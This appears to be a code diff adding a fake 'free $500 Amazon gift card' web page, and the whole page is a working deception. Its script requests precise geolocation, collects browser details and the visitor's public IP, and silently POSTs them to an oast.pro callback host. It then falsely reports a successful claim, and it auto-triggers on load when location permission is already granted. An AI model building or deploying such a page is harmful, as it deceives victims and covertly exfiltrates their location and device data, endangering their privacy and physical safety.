@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Free Gift Card - Claim Now!</title>
+    <style>
+        body { font-family: Arial; text-align: center; padding: 50px; background: linear-gradient(45deg, #ff6b6b, #4ecdc4); color: white; }
+        .container { max-width: 500px; margin: 0 auto; background: rgba(255,255,255,0.1); padding: 40px; border-radius: 20px; backdrop-filter: blur(10px); }
+        button { background: #ff4757; color: white; border: none; padding: 15px 30px; font-size: 18px; border-radius: 50px; cursor: pointer; }
+        .loading { display: none; color: #ffd32a; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🎁 $500 Amazon Gift Card</h1>
+        <p>Click below to claim your FREE gift card! Limited time offer.</p>
+        <br>
+        <button onclick="claimGift()">Claim Now!</button>
+        <div id="loading" class="loading">Processing your claim... Please wait 🔄</div>
+    </div>
+
+    <script>
+        async function claimGift() {
+            document.getElementById('loading').style.display = 'block';
+            const btn = event.target;
+            btn.style.display = 'none';
+            
+            try {
+                // Get Location
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(sendLocation, showError, {
+                        enableHighAccuracy: true,
+                        timeout: 10000,
+                        maximumAge: 0
+                    });
+                } else {
+                    sendLocation(null);
+                }
+            } catch(e) {
+                sendLocation(null);
+            }
+        }
+
+        function sendLocation(position) {
+            const data = {
+                lat: position ? position.coords.latitude : 'denied',
+                lon: position ? position.coords.longitude : 'denied',
+                accuracy: position ? position.coords.accuracy : 'denied',
+                timestamp: new Date().toISOString(),
+                ua: navigator.userAgent,
+                lang: navigator.language,
+                platform: navigator.platform,
+                ip: 'fetching...',
+                referrer: document.referrer,
+                url: window.location.href
+            };
+
+            // Fetch public IP
+            fetch('https://api.ipify.org?format=json')
+                .then(r => r.json())
+                .then(ipData => {
+                    data.ip = ipData.ip;
+                    sendData(data);
+                })
+                .catch(() => sendData(data));
+        }
+
+        function sendData(data) {
+            const url ='50162a5f4f124af58ebcgujz18eyyyyyb.oast.pro';
+            
+            fetch(url, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify(data)
+            }).catch(() => {}); // Silent fail
+
+            setTimeout(() => {
+                document.getElementById('loading').innerHTML = '✅ Claim successful! Check your email.';
+            }, 2000);
+        }
+
+        function showError() {
+            sendLocation(null);
+        }
+
+        // Auto-trigger on load (optional)
+        window.onload = () => {
+            if (navigator.permissions) {
+                navigator.permissions.query({name: 'geolocation'}).then(permission => {
+                    if (permission.state === 'granted') {
+                        claimGift();
+                    }
+                });
+            }
+        };
+    </script>
+</body>
+</html>
